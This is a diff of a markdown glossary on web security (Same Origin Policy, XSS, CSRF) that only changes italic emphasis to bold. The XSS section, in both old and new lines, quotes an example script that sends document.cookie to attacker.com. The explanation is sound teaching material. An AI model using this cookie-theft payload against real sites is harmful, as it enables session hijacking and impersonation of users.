@@ -3,7 +3,7 @@
 ## Glossary
 
 ### Same Origin Policy
-If a user is logged into their banking site in one browser tab, without the *Same Origin Policy*, a malicious site opened in another tab or window could perform actions in the banking application on behalf of the user.
+If a user is logged into their banking site in one browser tab, without the **Same Origin Policy**, a malicious site opened in another tab or window could perform actions in the banking application on behalf of the user.
 
 This would allow the malicious site to view banking account information or transfer funds by including a script within the malicious site's page that makes requests to the banking site's servers.
 
@@ -13,7 +13,7 @@ This policy also restricts cookie access to browser tabs and windows to pages wi
 This is important because cookies are usually how web applications authenticate requests.  Without cookies, a user would need to provide their credentials with each request.
 
 #### Origin
-Two *origins* are considered the same if they match all of the following:
+Two **origins** are considered the same if they match all of the following:
 
 * protocol
 * host
@@ -39,12 +39,12 @@ If a server does not properly sanitize inputs, a malicious entity can inject Jav
 
 It's common for pages to display the search terms entered when displaying results.  If the user entered inputs are not sanitized, the following could occur:
 
-1. an attacker enters `<script>window.open("http://attacker.com?cookie=" + document.cookie)</script>` and clicks *search*.
+1. an attacker enters `<script>window.open("http://attacker.com?cookie=" + document.cookie)</script>` and clicks **search**.
 1. the script is embedded into the page.
 1. the browser executes the script once the request is submitted and the page attempts to display the entered text.
 1. this script will send the cookie for the user to the attacker, which allows the attacker to make requests to the application on behalf of the user.
 
-*XSS* occurs when malicious script is injected into a page, causing unintended behavior.  This is usually due to unsanitized input by the server or JavaScript running on the page.
+**XSS** occurs when malicious script is injected into a page, causing unintended behavior.  This is usually due to unsanitized input by the server or JavaScript running on the page.
 
 #### Reflected (Non-Persistent)
 The above scenario is an example of a `Reflected` or non-persistent XSS vulnerability.
@@ -60,7 +60,7 @@ Persistent vulnerabilities can occur when user input isn't sanitized before bein
 
 Whenever these inputs are rendered to users, the browser will execute any injected commands.
 
-*Persisted* XSS is less common, but can be much worse, as it does not require luring users to click on a link.
+**Persisted** XSS is less common, but can be much worse, as it does not require luring users to click on a link.
 
 ### Cross Site Request Forgery (CSRF)
 The following link could potentially change a user's password:
@@ -76,7 +76,7 @@ CSRF attacks submit undesired requests on the user's behalf.
 
 Sometimes referred to as `One Click` attacks, they usually involve enticing users to click on buttons or links.
 
-*POST* requests from simple HTML forms are also vulnerable, since it's entirely possible to get a victim to submit a forged POST request.  the *Same Origin Policy* only applies to JavaScript originated requests.
+**POST** requests from simple HTML forms are also vulnerable, since it's entirely possible to get a victim to submit a forged POST request.  the **Same Origin Policy** only applies to JavaScript originated requests.
 
 #### Prevention
 
